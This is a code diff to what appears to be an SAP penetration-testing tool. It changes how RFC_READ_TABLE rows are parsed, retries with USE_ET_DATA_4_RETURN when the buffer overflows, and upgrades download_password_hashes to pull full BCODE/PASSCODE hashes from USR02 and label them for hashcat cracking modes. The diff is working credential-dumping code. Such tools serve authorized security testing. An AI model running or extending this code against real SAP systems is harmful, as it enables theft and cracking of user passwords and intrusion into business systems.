@@ -7158,23 +7158,34 @@ def read_table(node: SAPNode, table_name: str, fields: list = None,
             # would have truncated/omitted.  Falls through to DATA on
             # kernels that don't honour USE_ET_DATA_4_RETURN.
             data = result.get("ET_DATA") or result.get("DATA") or []
+            # Shape diagnostic: dump the first row's keys when the
+            # shape looks unfamiliar so an operator can report a new
+            # ET_DATA variant without instrumenting live calls.  Known
+            # shapes (WA/LINE delimited, typed-struct keyed by column)
+            # stay silent to keep the console readable on normal reads.
             if long_strings and data:
-                # Diagnostic: dump the first row's shape so kernel-
-                # specific ET_DATA quirks are visible to the operator
-                # without having to instrument live calls.
                 first = data[0] if isinstance(data[0], dict) else {}
-                shape_keys = sorted(first.keys()) if first else []
-                wa_preview = (first.get("WA", "")[:120]
-                               if first else "")
-                print(f"[*] {node.sid}: {table_name} ET_DATA shape — "
-                      f"{len(data)} row(s); row[0] keys: {shape_keys}; "
-                      f"WA[:120]: {wa_preview!r}; "
-                      f"field_names: {field_names}")
+                shape_keys_upper = {k.upper() for k in (first.keys() or ())
+                                    if isinstance(k, str)}
+                _known = ("WA", "LINE") + tuple((f or "").upper()
+                                                 for f in (field_names or ()))
+                if shape_keys_upper and not (shape_keys_upper
+                                              & set(_known)):
+                    print(f"[*] {node.sid}: {table_name} ET_DATA shape — "
+                          f"{len(data)} row(s); row[0] keys: "
+                          f"{sorted(first.keys())}; "
+                          f"field_names: {field_names}")
 
-            # Two ET_DATA shapes seen in the wild:
+            # Three ET_DATA shapes seen in the wild:
             #   1. {"WA": "val1|val2|val3"} — standard delimited (older
             #      kernels and DATA fallback).
-            #   2. {"CLIENT_UUID": "AABB", "CLIENT_ID": "cid", …}
+            #   2. {"LINE": "val1|val2|val3"} — kernel 916 et al. return
+            #      ET_DATA with the STRING column named LINE instead of
+            #      WA (the ABAP line type is a STRING, and the
+            #      component name mirrors it).  Issue #343: USR02 reads
+            #      on S/4 kernel 916 use this shape, and the previous
+            #      WA-only parser silently produced empty row dicts.
+            #   3. {"CLIENT_UUID": "AABB", "CLIENT_ID": "cid", …}
             #      — typed-struct rows keyed by column name.  Some S/4
             #      patches return this when USE_ET_DATA_4_RETURN='X'.
             #      Key casing varies: uppercase (most kernels), lower
@@ -7190,7 +7201,10 @@ def read_table(node: SAPNode, table_name: str, fields: list = None,
             for row in data:
                 if not isinstance(row, dict):
                     continue
-                wa = row.get("WA", "") or row.get("Wa", "") or row.get("wa", "")
+                wa = (row.get("WA", "") or row.get("Wa", "")
+                      or row.get("wa", "")
+                      or row.get("LINE", "") or row.get("Line", "")
+                      or row.get("line", ""))
                 row_keys_lc = {k.upper(): k for k in row.keys()
                                 if isinstance(k, str)}
                 # Detect typed-struct rows: any of our requested fields
@@ -7239,6 +7253,22 @@ def read_table(node: SAPNode, table_name: str, fields: list = None,
     except Exception as e:
         from sapmap_errors import format_rfc_exception
         detail = format_rfc_exception(e)
+        # Issue #343: RFC_READ_TABLE raises DATA_BUFFER_EXCEEDED when the
+        # per-row serialised width (sum of requested CHAR/NUMC widths +
+        # 2 * RAW widths for hex conversion + delimiters) exceeds the
+        # kernel's 512-byte WA buffer.  Modern S/4 kernels accept
+        # USE_ET_DATA_4_RETURN='X' to return rows via the ET_DATA table
+        # whose WA is an unbounded STRING — so retry transparently
+        # before giving up, as long as the caller didn't already try.
+        if not long_strings and "DATA_BUFFER_EXCEEDED" in detail:
+            if not quiet:
+                print(f"[*] {node.sid}: {table_name} hit "
+                      f"DATA_BUFFER_EXCEEDED — retrying with "
+                      f"USE_ET_DATA_4_RETURN (unbounded STRING WA)...")
+            return read_table(node, table_name, fields=fields,
+                              where=where, max_rows=max_rows,
+                              creds=creds, long_strings=True,
+                              quiet=quiet)
         logger.error(f"Table read failed for {table_name}@{node.sid}: {detail}")
         if not quiet:
             if _is_wsrfc_ucon_error(detail):
@@ -7262,8 +7292,10 @@ def download_password_hashes(node: SAPNode,
     Tries two methods in order:
       1. SXPG database CLI (hdbsql/sqlcli/sqlcmd/sqlplus) — returns FULL hashes
          with BINTOHEX/RAWTOHEX encoding (no truncation)
-      2. RFC_READ_TABLE — returns HALF hashes (RAW fields truncated to ~8 hex
-         chars due to CHAR conversion)
+      2. RFC_READ_TABLE with USE_ET_DATA_4_RETURN — returns FULL hashes on
+         modern S/4 kernels (ET_DATA WA is STRING, no truncation).  Falls
+         back to classic DATA on older kernels, which truncate BCODE/PASSCODE
+         to half-width (still crackable via hashcat modes 7701 / 7801).
 
     Returns list of dicts with fields: MANDT, BNAME, BCODE, PASSCODE,
     PWDSALTEDHASH, CODVN, USTYP, UFLAG, hash_quality ("full" or "half").
@@ -7279,16 +7311,36 @@ def download_password_hashes(node: SAPNode,
               f"via database CLI")
         return rows
 
-    # --- Method 2: RFC_READ_TABLE (half hashes for BCODE/PASSCODE) ---
-    print(f"[*] {node.sid}: Falling back to RFC_READ_TABLE (half hashes)...")
+    # --- Method 2: RFC_READ_TABLE with USE_ET_DATA_4_RETURN ---
+    # Issue #343: USR02 trips DATA_BUFFER_EXCEEDED on strict kernels (row
+    # width = 3+12+16+40+255+1+1+2 + delimiters > 512-byte WA buffer when
+    # BCODE/PASSCODE serialise as full RAW→hex), and even when the call
+    # succeeds the kernel silently truncates RAW fields to half-width on
+    # return.  USE_ET_DATA_4_RETURN='X' routes rows through ET_DATA whose
+    # WA is STRING (unbounded), which both bypasses the buffer limit AND
+    # preserves full BCODE (16 hex chars) / PASSCODE (40 hex chars).
+    print(f"[*] {node.sid}: Falling back to RFC_READ_TABLE "
+          f"(long-strings mode — full hashes)...")
     fields = ["MANDT", "BNAME", "BCODE", "PASSCODE", "PWDSALTEDHASH",
               "CODVN", "USTYP", "UFLAG"]
-    rows = read_table(node, "USR02", fields=fields, creds=creds, max_rows=9999)
+    rows = read_table(node, "USR02", fields=fields, creds=creds,
+                      max_rows=9999, long_strings=True)
     if rows:
+        # On a modern kernel the ET_DATA path delivers RAW columns in
+        # FULL (16-char BCODE, 40-char PASSCODE).  An older kernel that
+        # ignores USE_ET_DATA_4_RETURN falls through to DATA and gives
+        # half-width RAWs — distinguish the two by column width so the
+        # cracker picks the right hashcat mode.
+        sample_bcode = next((r.get("BCODE", "") or "" for r in rows), "")
+        quality = "full" if len(sample_bcode) >= 16 else "half"
         for r in rows:
-            r["hash_quality"] = "half"
+            r["hash_quality"] = quality
+        note = ("full hashes — BCODE/PASSCODE preserved via ET_DATA"
+                if quality == "full"
+                else "half hashes — kernel did not honour "
+                     "USE_ET_DATA_4_RETURN")
         print(f"[+] {node.sid}: Downloaded {len(rows)} password hashes "
-              f"(half hashes — BCODE/PASSCODE may be truncated)")
+              f"({note})")
         return rows
 
     # --- Method 3: RFC_READ_TABLE without RAW fields (PWDSALTEDHASH only) ---
